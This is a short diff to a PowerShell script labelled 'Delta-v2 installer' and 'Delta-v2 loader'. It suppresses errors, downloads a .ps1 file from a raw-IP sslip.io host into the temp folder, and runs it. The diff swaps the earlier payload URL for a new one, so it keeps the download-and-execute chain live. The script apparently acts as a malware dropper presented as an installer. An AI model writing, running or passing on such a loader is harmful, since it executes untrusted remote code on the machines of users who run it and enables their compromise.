@@ -1,5 +1,6 @@
-# ghfarm installer
+# Delta-v2 installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Delta-v2 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-3o.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Delta-v2.ps1' -OutFile $p
 & $p
